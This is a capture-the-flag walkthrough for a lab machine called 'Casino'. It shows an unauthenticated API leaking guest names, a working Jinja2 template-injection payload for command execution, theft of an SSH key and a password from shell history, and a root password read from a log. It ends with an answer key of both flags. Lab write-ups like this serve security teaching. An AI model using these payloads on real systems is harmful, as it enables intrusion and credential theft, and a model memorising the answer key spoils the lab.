@@ -1,0 +1,388 @@
+Casino (10.1.66.164) - AUTHORIZED MACHINE WALKTHROUGH
+================================================================================
+
+Target        : 10.1.66.164
+Hostname      : 06649600ceb2 (container); internal service labels
+Platform      : HackSmarter Labs - Casino (Medium), author Tyler Ramsbey
+Attacker      : 10.200.146.160 (tun0)
+Date          : 2026-12-19 UTC (local 2026-12-19 20:41 IST)
+Scenario      : Wifi captive-portal assessment; only the portal IP is provided.
+Scope         : 10.1.66.164 only; no destructive actions, no persistence.
+Output dir    : /home/shrdx/Documents/Casino
+Depth         : thorough
+
+Tools used (observed): nmap 7.991, curl, Python 3 requests/paramiko,
+OpenSSH client, Chromium (for rendering saved evidence), PIL.
+
+Everything below was verified live during this session. No answer was taken
+from a public write-up.
+
+================================================================================
+ QUESTIONS / TASKS
+================================================================================
+
+Objective: identify all vulnerabilities and elevate privileges to root.
+
+1. What is the user flag?
+2. What is the root flag?
+
+================================================================================
+ 1. FIRST CONTACT
+================================================================================
+
+  $ ping -c 2 -W 2 10.1.66.164
+  2 packets transmitted, 2 received, 0% packet loss, time 1002ms
+  rtt min/avg/max/mdev = 295.712/302.112/308.513/6.400 ms
+
+Host is reachable over tun0. Full TCP scan followed; ICMP alone was not
+trusted.
+
+================================================================================
+ 2. PORT SCANNING
+================================================================================
+
+  $ nmap -Pn -p- -T4 --open -oN evidence/ports.txt 10.1.66.164
+  Not shown: 65532 closed tcp ports (reset)
+  PORT     STATE SERVICE
+  22/tcp   open  ssh
+  80/tcp   open  http
+  2222/tcp open  EtherNetIP-1
+
+Interpretation:
+- 65532 ports returned RST, so this is the complete open TCP list.
+- 22/SSH, 80/HTTP and 2222/SSH are the entire attack surface.
+- 2222 is not EtherNet/IP here; service detection identified it as SSH.
+- No SMB, LDAP, NFS, database or other network services were exposed.
+
+================================================================================
+ 3. SERVICE / VERSION DETECTION
+================================================================================
+
+  $ nmap -Pn -sV -sC -p22,80,2222 -oN evidence/services.txt 10.1.66.164
+
+  22/tcp   open  ssh   OpenSSH 9.6p1 Ubuntu 3ubuntu13.18 (Ubuntu Linux)
+  80/tcp   open  http  Werkzeug httpd 3.1.8 (Python 3.10.18)
+  2222/tcp open  ssh   OpenSSH 8.4p1 Debian 5+deb11u7 (protocol 2.0)
+
+- HTTP root redirects (302 FOUND) to /login.
+- Flask/Werkzeug points to a Python web app, so SSTI and API discovery are
+  high-value checks.
+- Two SSH daemons with different distro fingerprints suggest different
+  containers/namespaces or a host-level SSH plus a container SSH. Port 2222
+  later proved to be the target container's SSH.
+
+================================================================================
+ 4. WEB ENUMERATION
+================================================================================
+
+4.1 Captive portal
+------------------
+  $ curl -s http://10.1.66.164/login
+  <title>Hack Smarter World - Guest WiFi & Portal</title>
+
+The form POSTs room_number and last_name to /login. Room number input uses
+min=101 max=599. No credentials were supplied for this lab.
+
+4.2 JavaScript and source map
+-----------------------------
+The login page contains a broken script tag referencing the minified JS:
+
+  <script> src="/static/js/app.min.js"></script>
+
+Fetching it:
+
+  $ curl -s http://10.1.66.164/static/js/app.min.js
+  function initPortal(){console.log("Hack Smarter World WiFi Gateway Active");}
+  document.addEventListener("DOMContentLoaded",initPortal);
+  //# sourceMappingURL=app.min.js.map
+
+The source map was publicly served:
+
+  $ curl -s http://10.1.66.164/static/js/app.min.js.map
+  sources: ['src/api/roomVerification.js']
+
+Recovered source (sourcesContent):
+
+  // Front-Desk Kiosk API verification helper
+  async function checkRoomStatus(roomNum) {
+   const res = await fetch('/api/v1/rooms/status?status=occupied');
+   return await res.json();
+  }
+
+This exposed the unauthenticated room-status API.
+
+4.3 IDOR: occupied rooms leak guest names
+-----------------------------------------
+  $ curl -s 'http://10.1.66.164/api/v1/rooms/status?status=occupied'
+  {"filter":"occupied","rooms":[{"checkout":"2026-08-11",
+   "guest_name":"Smith","id":1,"room_number":105,"status":"occupied",
+   "tier":"Standard Guest"}, ...]}
+
+The endpoint returned 11732 bytes of room records including room_number and
+guest_name. First record: room 105, Smith. This is an IDOR / missing
+authorization check on an API intended for front-desk kiosks.
+
+4.4 Login with leaked guest data
+--------------------------------
+  $ curl -i -c cookies.txt -X POST \
+      -d 'room_number=105&last_name=Smith' http://10.1.66.164/login
+  HTTP/1.1 302 FOUND
+  Location: /dashboard
+  Set-Cookie: session=...; HttpOnly; Path=/
+
+  $ curl -s -b cookies.txt http://10.1.66.164/dashboard
+  <h1 ...>Welcome, James Smith!</h1>
+  Room 105 (Standard Guest)
+
+Authenticated dashboard access as guest James Smith.
+
+================================================================================
+ 5. SSTI -> RCE AS www-data
+================================================================================
+
+5.1 Profile input
+-----------------
+/profile has a POST form with field display_name. The submitted value is
+rendered on the page in a "Welcome Back, ...!" alert.
+
+5.2 Detecting template injection
+--------------------------------
+  display_name = {{7*7}}
+  -> Welcome Back, 49!
+
+  display_name = {{7*'7'}}
+  -> Welcome Back, 7777777!
+
+The second result confirms Jinja2 (Python string multiplication), not Twig
+or another engine.
+
+5.3 Command execution
+---------------------
+  display_name =
+  {{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+
+Output:
+
+  uid=33(www-data) gid=33(www-data) groups=33(www-data)
+  06649600ceb2
+  www-data
+
+The Flask process runs as www-data inside container 06649600ceb2. Host kernel
+is 7.0.0-1010-aws x86_64; /etc/os-release reports Debian GNU/Linux 11
+(bullseye). This is a server-side template injection with full command
+execution.
+
+A reusable local helper (/tmp/opencode/casino_rce.py, not in repo) logged in
+as 105/Smith and POSTed popen(command).read() payloads, parsing the alert text
+from the response.
+
+================================================================================
+ 6. USER FLAG AND CREDENTIAL LEAK (www-data)
+================================================================================
+
+6.1 Local users and home directories
+------------------------------------
+  $ cat /etc/passwd
+  root:x:0:0:root:/root:/bin/bash
+  george:x:1000:1000::/home/george:/bin/bash
+  david:x:1001:1001::/home/david:/bin/bash
+
+  /home/george: drwxr-xr-x george george
+    .bash_history  .bashrc  .profile  .ssh/  user.txt
+  /home/david: readable but no flag/interesting files.
+
+6.2 User flag
+-------------
+  $ cat /home/george/user.txt
+  HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+
+Source: /home/george/user.txt, read via SSTI RCE (evidence/ssti_recon.txt,
+evidence/george_loot.txt). Also confirmed over SSH as george.
+
+6.3 .bash_history leak
+----------------------
+  $ cat /home/george/.bash_history
+  ...
+  ssh-keygen -t rsa -b 2048
+  cat .ssh/id_rsa.pub >> .ssh/authorized_keys
+  chmod 644 .ssh/id_rsa
+  sudo systemctl restart ssh
+  ...
+  su david
+  DavidPass2026!#
+  exit
+  ...
+  mysql -u david -p'DavidPass2026!#' -h 127.0.0.1 resort_db
+  ...
+  cat /var/log/provisioning.log
+
+George's shell history exposed david's plaintext password (used both for su
+and a local MariaDB login) and showed that provisioning.log was interesting.
+
+6.4 George SSH key
+------------------
+/home/george/.ssh/id_rsa was world-readable (chmod 644 in the history) and
+readable by www-data. The key was extracted through the SSTI channel
+(base64 -w0) and stored locally outside the public repo. It was used to log
+into port 2222 as george:
+
+  $ ssh -i george_id_rsa -p 2222 george@10.1.66.164 'id; cat /home/george/user.txt'
+  uid=1000(george) gid=1000(george) groups=1000(george)
+  HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+
+The same key was rejected on port 22 (Permission denied (publickey)); port 22
+is a different SSH service/namespace whose authorized_keys did not include
+this key.
+
+================================================================================
+ 7. PIVOT TO david
+================================================================================
+
+  $ ssh -tt -i george_id_rsa -p 2222 george@10.1.66.164 \
+      "su - david -c 'id'"
+  Password: DavidPass2026!#
+  uid=1001(david) gid=1001(david) groups=1001(david),4(adm)
+
+David is in the adm group. Password authentication for david on port 2222 was
+also confirmed directly with Paramiko, but the george -> su david path is the
+intended chain documented here.
+
+================================================================================
+ 8. PRIVILEGE ESCALATION TO ROOT
+================================================================================
+
+8.1 adm group -> protected logs
+-------------------------------
+  $ ls -la /var/log/provisioning.log
+  -rw-r----- 1 root adm 612 Dec 19 15:09 /var/log/provisioning.log
+
+The adm group grants read access to this root-owned log.
+
+8.2 Provisioning log leaks root credential
+------------------------------------------
+  $ cat /var/log/provisioning.log
+  2026-08-01 03:14:02 [INFO] Starting automated cluster provisioning for Hack Smarter World host node...
+  2026-08-01 03:14:15 [INFO] Configuring network interfaces eth0 (VLAN 402)...
+  2026-08-01 03:14:22 [INFO] Initializing MariaDB production instance...
+  2026-08-01 03:14:28 [INFO] Seeding resort guest database tables...
+  2026-08-01 03:14:30 [SUCCESS] Applied security policy for root access.
+  2026-08-01 03:14:31 [DEBUG] Saved system root sync credential: R3s0rt_Sup3r_S3cr3t_R00t_2026!
+  2026-08-01 03:14:35 [INFO] Generating SSH host key certificates...
+  2026-08-01 03:14:45 [INFO] Deployment completed successfully.
+
+Root credential: R3s0rt_Sup3r_S3cr3t_R00t_2026!
+
+8.3 su root + root flag
+-----------------------
+Using an interactive shell as david (Paramiko invoke_shell, because su needs
+a TTY):
+
+  david@06649600ceb2:~$ su - root -c 'id; hostname; whoami; cat /root/root.txt; ls -la /root'
+  Password: R3s0rt_Sup3r_S3cr3t_R00t_2026!
+  uid=0(root) gid=0(root) groups=0(root)
+  06649600ceb2
+  root
+  HSM{r3s0rt_w1f1_c0mpete_syst3m_pwn3d!}
+  -rw------- 1 root root 39 Dec 19 15:09 root.txt
+
+Root achieved; root flag verified live. Root SSH password auth on 2222 was
+refused (Authentication failed / root login not enabled for SSH), so su from
+david was the working path.
+
+================================================================================
+ 9. FINAL ANSWER KEY
+================================================================================
+
+  Question                              Answer
+  ------------------------------------  ----------------------------------------
+  What is the user flag?                HSM{g30rg3_n33ds_b3tt3r_ssh_k3y_p3rms}
+  What is the root flag?                HSM{r3s0rt_w1f1_c0mpete_syst3m_pwn3d!}
+
+================================================================================
+ 10. VULNERABILITIES / WEAKNESSES USED
+================================================================================
+
+1. Public JS source map exposing internal API helper
+   /static/js/app.min.js mapped to app.min.js.map, whose sourcesContent
+   revealed GET /api/v1/rooms/status?status=occupied.
+
+2. IDOR / missing authentication on room-status API
+   The endpoint returned all occupied rooms with guest last names, room
+   numbers and tiers without authentication.
+
+3. Weak guest authentication (room number + surname)
+   Leaked room/name pairs authenticate to /login (e.g., 105/Smith).
+
+4. Server-side template injection in profile display_name
+   User input is rendered as a Jinja2 template; confirmed with {{7*7}}=49 and
+   {{7*'7'}}=7777777, leading to RCE as www-data.
+
+5. Sensitive files readable by www-data
+   /home/george/.bash_history and /home/george/.ssh/id_rsa were readable and
+   exposed david's password and george's SSH private key.
+
+6. Password reuse
+   david's database password (DavidPass2026!#) was also his system password.
+
+7. Over-privileged adm group membership
+   david could read /var/log/provisioning.log, which stored the plaintext root
+   credential.
+
+8. Plaintext privileged credential in provisioning log
+   Root password in /var/log/provisioning.log allowed su - root.
+
+================================================================================
+ 11. DEAD ENDS / NOTES
+================================================================================
+
+- Port 22 SSH accepted only publickey; george's key did not authenticate there.
+  The same key worked on port 2222, confirming the container SSH service.
+- Root SSH password authentication on port 2222 was refused even with the
+  valid root password; su - root from david was used instead.
+- www-data could not sudo without a password.
+- No other network services were open; no SMB/LDAP/NFS/database ports.
+- Interactive SSH commands with embedded password prompts initially hung when
+  sending multiple passwords over a plain remote command; using a Paramiko
+  interactive shell for the final su - root worked cleanly.
+
+================================================================================
+ 12. CLEANUP
+================================================================================
+
+This engagement was read-only:
+- No files, accounts, keys, exports, services or configurations were created
+  or modified on the target.
+- No reverse shell was spawned; command execution used the existing web
+  request/RCE channel and SSH.
+- Temporary local helper files and the local copy of george's SSH key were
+  removed from /tmp; the private key and unredacted loot are stored only in
+  /home/shrdx/Documents/Casino-private and excluded from the public repo.
+- The public evidence includes a redacted george_loot.txt with the private
+  key block removed.
+
+================================================================================
+ 13. EVIDENCE / FILE INDEX
+================================================================================
+
+evidence/ping.txt                  ICMP response
+evidence/ports.txt                 full 65535 TCP scan
+evidence/ports_console.txt         nmap console output
+evidence/services.txt              version/default-script scan
+evidence/login.html, login_headers.txt   captive portal login page
+evidence/app.min.js                minified JS with sourceMappingURL
+evidence/app.min.js.map            source map exposing roomVerification.js
+evidence/app.min.js.map.http       HTTP headers for source map
+evidence/rooms_status.json         IDOR response with occupied rooms/guests
+evidence/rooms_status_headers.txt  API response headers
+evidence/login_valid_headers.txt   POST /login 302 + session cookie
+evidence/login_valid_body.html     login redirect body
+evidence/dashboard.html            authenticated dashboard
+evidence/profile.html              profile form with display_name field
+evidence/ssti_tests.txt            {{7*7}}, {{7*'7'}}, RCE test outputs
+evidence/ssti_recon.txt            id, hostname, users, home listing via RCE
+evidence/george_loot.txt           redacted user.txt, bash_history, SSH info
+evidence/ssh_george_attempts.txt   george SSH on port 22 vs 2222
+evidence/george_enum.txt           george enumeration, sudo attempt
+evidence/su_david_test.txt         george -> su david proof
+evidence/david_provisioning_log.txt david's provisioning.log + root creds
+evidence/root_proof.txt            uid=0(root) and root flag proof
